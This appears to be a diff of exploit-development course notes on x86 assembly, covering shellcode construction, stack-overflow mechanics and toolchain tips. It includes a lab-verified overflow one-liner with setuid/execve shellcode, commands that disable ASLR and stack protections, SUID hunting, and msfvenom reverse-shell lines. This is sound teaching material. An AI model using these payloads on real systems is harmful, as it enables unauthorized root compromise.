@@ -6,7 +6,7 @@
 
 Intro-level x86 (32-bit) assembly for exploit development — registers, flags, syscalls, and the toolchain that turns a `.asm` file into raw opcodes you can drop into a payload. The goal isn't writing applications in assembly; it's reading disassembly, hand-crafting shellcode with no null bytes, and understanding what a stack smash actually does to `EIP`.
 
-Antisyphon course notes, 2023-12-07. Pairs with [[Shells & Payloads]], [[AV & EDR Evasion]], [[Linux Priv Esc]].
+Antisyphon course notes, 2023-12-07. Pairs with [[Class notes/HTB Academy/CPTS v2 (claude)/Shells & Payloads|Shells & Payloads]], [[Techniques/AV & EDR Evasion|AV & EDR Evasion]], [[Class notes/HTB Academy/CPTS v2 (claude)/Linux Priv Esc|Linux Priv Esc]].
 
 ---
 
@@ -14,12 +14,14 @@ Antisyphon course notes, 2023-12-07. Pairs with [[Shells & Payloads]], [[AV & ED
 
 | Tool | Use |
 |---|---|
-| [[Tools/Exploit Development/GDB-pwndbg\|GDB + GEF/pwndbg]] | Debug, single-step, inspect registers and stack; GEF adds `shellcode`/`pattern` helpers |
+| [[Tools/Exploit Development/GDB-pwndbg\|GDB + GEF/pwndbg]] | Debug, single-step, inspect registers and stack; GEF adds `pattern` and `checksec` helpers |
 | [[Tools/Exploit Development/NASM\|NASM]] | Assemble `.asm` → `.o` object file |
 | [[Tools/Exploit Development/pwntools\|pwntools]] | `pwn asm` / `pwn disasm` — assemble or disassemble without a full build |
 | `gcc` | Compile C, or assemble+link in one step ([docs](https://gcc.gnu.org/onlinedocs/)) |
 | `ld` | Link the object file into an ELF |
-| `objdump` | Disassemble an ELF and dump opcode bytes |
+| `objdump` / `ndisasm` | Disassemble an ELF (`objdump`) or a raw blob (`ndisasm -b32 blob.bin`, ships with nasm) and dump opcode bytes |
+| [[Tools/Exploit Development/checksec\|checksec]] | NX / canary / PIE / RELRO status of a binary, before you plan the exploit |
+| [[Tools/Exploit Development/ROPgadget\|ROPgadget]] | Find a `jmp esp` / `call esp` return target, or ROP gadgets once NX is on |
 | `strace` | Trace the syscalls a binary actually makes — fastest way to see what an ELF does |
 
 ---
@@ -60,7 +62,10 @@ The original class note deferred this to "see assembly notes" — no such note e
 
 ![[x86-sub-registers.svg]]
 
-Same pattern for `EBX`/`ECX`/`EDX`. `ESI`, `EDI`, `EBP`, `ESP` have 16-bit forms (`SI`, `DI`, `BP`, `SP`) but no 8-bit halves.
+Same pattern for `EBX`/`ECX`/`EDX`. `ESI`, `EDI`, `EBP`, `ESP` have 16-bit forms (`SI`, `DI`, `BP`, `SP`) but no 8-bit halves in 32-bit mode. 64-bit mode adds `SIL`/`DIL`/`BPL`/`SPL` and `R8B`–`R15B`.
+
+> [!warning]
+> In 64-bit mode, writing a 32-bit register **zero-extends** into the full 64 bits (`mov eax, 1` clears the top half of `RAX`). Writing an 8- or 16-bit part (`mov al, 1`) leaves the rest untouched. That's why `xor eax, eax` is also the null-free way to zero `RAX`, and why `mov al, 59` only works after a zeroing `xor`.
 
 ### 64-bit differences
 
@@ -74,6 +79,21 @@ Same pattern for `EBX`/`ECX`/`EDX`. `ESI`, `EDI`, `EBP`, `ESP` have 16-bit forms
 
 > [!warning]
 > Syscall numbers differ between the two tables — `execve` is 11 on 32-bit but 59 on 64-bit. Never carry a number across architectures.
+
+### Calling conventions — functions vs syscalls
+
+Syscall registers (above) are a kernel ABI. **Function** calls use a different convention, and it's what you read in disassembly and what you set up for ret2libc/ROP:
+
+| Convention | Where | Args | Return | Who cleans the stack |
+|---|---|---|---|---|
+| `cdecl` | 32-bit Linux/Windows C default | Stack, pushed right-to-left | `EAX` | Caller (`add esp, N` after the `call`) |
+| `stdcall` | 32-bit Win32 API (`kernel32`, `user32`…) | Stack, right-to-left | `EAX` | Callee (`ret N`) |
+| `fastcall` (MS) | 32-bit Windows, opt-in | `ECX`, `EDX`, then stack | `EAX` | Callee |
+| System V AMD64 | 64-bit Linux/macOS/BSD | `RDI, RSI, RDX, RCX, R8, R9`, then stack | `RAX` | Caller; stack 16-byte aligned at `call` |
+| Microsoft x64 | 64-bit Windows | `RCX, RDX, R8, R9`, then stack + **32-byte shadow space** | `RAX` | Caller |
+
+> [!note]
+> The 4th argument is `RCX` for a SysV *function* call but `R10` for a Linux *syscall*: the `syscall` instruction overwrites `RCX` with the return address (and `R11` with RFLAGS). A misaligned stack (not 16-byte aligned at `call`) is the classic reason a 64-bit ret2libc `system()` crashes inside `movaps`. Add one extra `ret` gadget to realign it.
 
 ---
 
@@ -259,6 +279,14 @@ ld -m elf_i386 shell.o -o shell
 
 # One-step build from C: 32-bit, executable stack, debug symbols
 gcc -m32 -z execstack -g vuln.c -o vuln
+# Classic-lab build: also turn off the canary and PIE so the textbook overflow works
+gcc -m32 -z execstack -fno-stack-protector -no-pie -g vuln.c -o vuln
+# -m32 on Kali/Debian needs the 32-bit libc: sudo apt install gcc-multilib
+#   (without it: "cannot find Scrt1.o / crti.o")
+
+# Turn ASLR off for ONE process — no sudo, nothing system-wide (lab-verified):
+setarch "$(uname -m)" -R ./vuln
+#   vs the global switch (root): echo 0 | sudo tee /proc/sys/kernel/randomize_va_space
 ```
 
 | Flag | Meaning |
@@ -267,6 +295,8 @@ gcc -m32 -z execstack -g vuln.c -o vuln
 | `-m elf_i386` | `ld` target: 32-bit x86 |
 | `-m32` | `gcc`: build 32-bit |
 | `-z execstack` | Mark the stack executable — required for classic stack shellcode |
+| `-fno-stack-protector` | No stack canary — otherwise the overflow aborts with `*** stack smashing detected ***` |
+| `-no-pie` | Fixed load address — otherwise code addresses move every run under ASLR |
 | `-g` | Include debug symbols |
 
 ```bash
@@ -279,7 +309,7 @@ pwn disasm '31c0'
 ```
 
 > [!warning]
-> It is `objdump -M intel` (capital M — "disassembler options"), not `-m intel`. Lowercase `-m` sets the *machine architecture* and will either error or silently do the wrong thing. The original note had this wrong.
+> It is `objdump -M intel` (capital M — "disassembler options"), not `-m intel`. Lowercase `-m` sets the *machine architecture*. Lab check: `objdump -d -m intel` gives no error and silently prints **AT&T** syntax (`xor %eax,%eax`), so the mistake is easy to miss. (`-m i386:intel` is a valid machine spelling that does give Intel syntax.) The original note had this wrong.
 
 ---
 
@@ -301,13 +331,14 @@ gdb -q -c core.27125      # post-mortem on a core dump
 GEF extras that matter for shellcode work:
 
 ```text
-gef> shellcode search bind      # search the shell-storm archive
-gef> shellcode get <id>         # download a specific sample
 gef> pattern create 200         # cyclic pattern for offset discovery
 gef> pattern search $esp        # reports the offset directly
 gef> checksec                   # NX / canary / PIE / RELRO status
 gef> config context.show_opcodes_size 8
 ```
+
+> [!note]
+> **GEF no longer has a `shellcode` command.** The old `shellcode search` / `shellcode get` wrapped the shell-storm.org API and is gone from current GEF (checked against `gef.py` on main, 2026-12-21). For ready-made shellcode use pwntools instead. `pwn shellcraft -l | grep i386.linux` lists the templates, and `pwn shellcraft i386.linux.sh -f hex` prints a null-free `execve("/bin///sh")` (verified: no `00` bytes). Or browse shell-storm.org / Exploit-DB by hand, and **read any downloaded shellcode before running it**.
 
 > [!tip]
 > On a core dump, search for `0x41414141` — four `A`s in 32-bit, not five — to find where padding landed in `EIP`. `pattern create` / `pattern search` gets the offset without counting bytes.
@@ -380,13 +411,15 @@ gdb -q -c core.27125
 
 `\xca\x61\x55\x56` is the address `0x565561ca` written little-endian.
 
+What that address *is* matters more than its bytes. After `ret`, `ESP` points just past the overwritten return address, at the 4 filler bytes and then the shellcode. So the return target must hand control to `ESP`: typically a `jmp esp` / `call esp` instruction somewhere in the binary or a non-ASLR library. Find one with `ROPgadget --binary stack1 --only "jmp"` or `objdump -d stack1 | grep -E 'ff e4|ff d4'`. The filler `A`s are harmless on the way through, because `0x41` decodes as `inc ecx` (an accidental 4-byte sled). `0x5655xxxx` is where 32-bit PIE binaries land when ASLR is off. With ASLR on, this hardcoded address breaks every run (see `setarch -R` above).
+
 ### setuid(0) + execve — the version that works
 
 ```bash
 ./stack1 `perl -e 'print "A"x140 . "\xca\x61\x55\x56" . "\x41\x41\x41\x41" . "\x31\xc0\x89\xc3\xb0\x17\xcd\x80\x31\xc9\x31\xc0\x51\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x31\xd2\xb0\x0b\xcd\x80"'`; echo $?
 ```
 
-Disassembled:
+Lab-verified 2026-12-21: these exact bytes, wrapped in a bare 32-bit ELF (`nasm -f elf32` + `ld -m elf_i386`), spawn `/bin//sh`. `setuid(0)` just fails harmlessly when the binary isn't SUID. Disassembled:
 
 ```nasm
 xor eax, eax         ; 31 c0
@@ -419,12 +452,12 @@ mov ecx, esp         ; 89 e1
 `lea ecx, [esp+0xa]` lands **inside** the pushed string rather than at its start, so `argv[0]` pointed at a misaligned offset. Passing `NULL` for both `argv` and `envp` — as the working version does — avoids the problem entirely; `execve` accepts NULL for both.
 
 > [!tip]
-> Prefer `execve(path, NULL, NULL)` in shellcode. Building a correct `argv` array costs bytes and is a common source of silent failure.
+> Prefer `execve(path, NULL, NULL)` in shellcode. Building a correct `argv` array costs bytes and is a common source of silent failure. Since Linux 5.18 the kernel patches a NULL `argv` into a one-element `{""}` array and logs it (`dmesg`: *process 'sc' launched '/bin//sh' with NULL argv: empty string added*, seen in the lab). `/bin/sh` doesn't care, but a target program that reads `argv[0]` gets an empty string, and that log line is a detection artifact.
 
 ### Finding SUID targets
 
 ```bash
-sudo find / -user root -perm /4000 2>/dev/null | grep -v '/snap/'
+find / -user root -perm -4000 2>/dev/null | grep -v '/snap/'     # no sudo — you're hunting FROM an unprivileged shell
 ```
 
 The class objective was `chmod 0777 /etc/shadow` from a SUID-root context. `strace` on the target binary shows which syscalls it makes and where the injection point sits.
@@ -439,7 +472,7 @@ The class objective was `chmod 0777 /etc/shadow` from a SUID-root context. `stra
 | `int 3` | Breakpoint — the `0xCC` byte a debugger patches in |
 | `int 0x80` | Linux 32-bit syscall entry |
 
-Real-mode 16-bit interrupts (BIOS/UEFI at boot) are hardware interrupts and use `AL`/`AH` for their arguments — a separate world from the protected-mode software interrupts above.
+Real-mode BIOS services (`int 0x10` video, `int 0x13` disk) are also *software* interrupts, but into BIOS code. They take their function number in `AH`, and they only exist before the OS switches to protected mode. UEFI doesn't use interrupts for services at all (it uses function-pointer tables). *Hardware* interrupts (IRQs: timer, keyboard, NIC) are raised by devices, not by an `int` instruction.
 
 ---
 
@@ -466,13 +499,19 @@ mov bl, 1            ; SYS_SOCKET sub-call
 mov ecx, esp         ; pointer to the argument block on the stack
 int 0x80
 
-; Kernels >= 4.3 (i386): direct socket syscalls exist
-mov eax, 359         ; __NR_socket
-mov ebx, 2           ; AF_INET
-mov ecx, 1           ; SOCK_STREAM
-xor edx, edx         ; protocol 0
+; Kernels >= 4.3 (i386): direct socket syscalls exist — null-free form
+xor eax, eax
+mov ax, 359          ; __NR_socket (0x167)  -> 66 b8 67 01
+xor ebx, ebx
+mov bl, 2            ; AF_INET
+xor ecx, ecx
+mov cl, 1            ; SOCK_STREAM
+cdq                  ; EDX = 0 (sign-extends the positive EAX), protocol 0 — 1 byte
 int 0x80
 ```
+
+> [!warning]
+> The textbook form `mov eax, 359` / `mov ebx, 2` / `mov ecx, 1` assembles to `b8 67 01 00 00`, `bb 02 00 00 00`, `b9 01 00 00 00`: nine null bytes in three instructions (checked with `ndisasm`). It's fine in a standalone ELF, but it's dead as injected shellcode. Always zero the register, then load the low part.
 
 `man 2 socketcall` documents the sub-call numbering. Under `socketcall`, `EBX` holds the *sub-call* number and `ECX` points at the argument block — the arguments are **not** spread across registers the way they are for a direct syscall.
 
@@ -486,9 +525,12 @@ When the available buffer is too small for a full payload, inject a small stub t
 2. **Stage 2** — the real payload, delivered over the same socket.
 
 ```bash
-# Build a raw stage-2 blob with pwntools
+# Build a raw stage-2 blob with pwntools (default arch is i386; add -c amd64 for 64-bit)
 pwn asm 'nop; nop; mov eax,1; mov ebx,4; int 0x80' -f raw > exit.bin
+xxd exit.bin      # 9090 b801 0000 00bb 0400 0000 cd80 — lab output
 ```
+
+Stage 2 *can* contain null bytes, like the `00`s above, because `read()` copies an exact byte count instead of stopping at a terminator. That's a real advantage of staging: only the tiny stage-1 stub has to be bad-char clean.
 
 > [!warning]
 > Use a plain ASCII hyphen in `-f raw`. The original note had an en-dash (`–f`), which the shell passes through as a literal argument and pwntools rejects. Copy-pasting from OneNote or Word is the usual source.
@@ -503,11 +545,28 @@ Encoders exist to get a payload past byte filters, not to defeat detection on th
 - **XOR** is the standard choice — self-inverse, tiny decoder stub, one instruction per byte
 - The decoder stub itself must contain no bad bytes, which is the real constraint
 
-Related: [[AV & EDR Evasion]].
+Related: [[Techniques/AV & EDR Evasion|AV & EDR Evasion]].
 
 ### NOP sleds
 
 `0x90` is `NOP`. A sled gives an imprecise return address room to land, but a long run of `\x90` is one of the oldest IDS signatures there is — keep it minimal, or substitute semantically-equivalent junk instructions.
+
+---
+
+## Other platforms — what changes
+
+The register/stack/flags material above is the same on any x86 CPU. What changes per OS is how you reach the kernel and how shellcode finds things:
+
+| | Linux | Windows | macOS |
+|---|---|---|---|
+| 32-bit userland | Yes (`int 0x80`) | Yes (WoW64 on 64-bit Windows) | **Gone** since 10.15 Catalina — no 32-bit processes |
+| Syscall numbers | Stable ABI — safe to hardcode | **Change between Windows builds**, so shellcode doesn't hardcode them. It walks the PEB → loader list → `kernel32.dll`/`ntdll.dll` export table and calls `WinExec` / `LoadLibraryA` / `CreateProcessA` | Stable per class. x86_64: `RAX = 0x2000000 + BSD number` (`execve` = `0x200003b`), then `syscall`. arm64: number in `X16`, `svc #0x80` |
+| "Get a shell" | `execve("/bin/sh")` | `WinExec("cmd.exe")` or a reverse shell via `ws2_32` | `execve("/bin/zsh")` (or `/bin/sh`) |
+| Debugger | gdb + GEF/pwndbg | [[Tools/Exploit Development/WinDbg\|WinDbg]], [[Tools/Exploit Development/Immunity-mona\|Immunity + mona]] (SEH, bad-char compare, `jmp esp` search) | lldb |
+| Generator | `pwn shellcraft`, `msfvenom -p linux/x86/...` | `msfvenom -p windows/shell_reverse_tcp -b '\x00'` | `msfvenom -p osx/x64/...` |
+
+> [!note]
+> The Windows column explains why Windows shellcode is so much longer than the 31-byte Linux one above: without stable syscall numbers, every payload carries its own API-resolution routine. The overflow mechanics (offset → overwrite EIP → `jmp esp` → shellcode) are identical, and so is the bad-character discipline. See [[Class notes/HTB Academy/CPTS v2 (claude)/Shells & Payloads|Shells & Payloads]] for msfvenom usage.
 
 ---
 
@@ -517,7 +576,7 @@ Related: [[AV & EDR Evasion]].
 |---|---|
 | Assemble to object | `nasm -f elf32 in.asm -o out.o` |
 | Link to ELF | `ld -m elf_i386 out.o -o out` |
-| Compile C, 32-bit, exec stack | `gcc -m32 -z execstack -g in.c -o out` |
+| Compile C, 32-bit, classic lab | `gcc -m32 -z execstack -fno-stack-protector -no-pie -g in.c -o out` (needs `gcc-multilib`) |
 | Disassemble (Intel) | `objdump -d -M intel ./bin` |
 | Assemble one-off | `pwn asm 'xor eax, eax; mov al, 1; int 0x80'` |
 | Disassemble bytes | `pwn disasm '31c0'` |
@@ -525,11 +584,14 @@ Related: [[AV & EDR Evasion]].
 | Debug / post-mortem | `gdb -q ./bin` · `gdb -q -c core.<pid>` |
 | Find overflow offset | `gef> pattern create 200` then `gef> pattern search $esp` |
 | Binary protections | `gef> checksec` |
-| Find shellcode sample | `gef> shellcode search bind` · `gef> shellcode get <id>` |
+| Ready-made shellcode | `pwn shellcraft i386.linux.sh -f hex` (GEF's `shellcode` command no longer exists) |
+| Disable ASLR for one run | `setarch "$(uname -m)" -R ./bin` |
+| Disassemble a raw blob | `ndisasm -b32 blob.bin` |
+| Find a `jmp esp` | `ROPgadget --binary ./bin --only "jmp"` · `objdump -d ./bin \| grep 'ff e4'` |
 | Syscall number lookup | `grep __NR_execve /usr/include/x86_64-linux-gnu/asm/unistd_32.h` |
 | Syscall signature | `man 2 execve` |
 | Trace syscalls | `strace ./bin` |
-| Find SUID binaries | `sudo find / -user root -perm /4000 2>/dev/null \| grep -v '/snap/'` |
+| Find SUID binaries | `find / -user root -perm -4000 2>/dev/null \| grep -v '/snap/'` |
 | Zero a register (no nulls) | `xor eax, eax` |
 | Test for zero | `test eax, eax` → `JZ` |
 | Push `/bin//sh` | `push 0x68732f2f` then `push 0x6e69622f` |
@@ -538,5 +600,5 @@ Related: [[AV & EDR Evasion]].
 ---
 
 *Created: 2023-12-07*
-*Updated: 2026-08-17*
-*Model: claude-opus-5*
+*Updated: 2026-12-21*
+*Model: claude-opus-5-5*
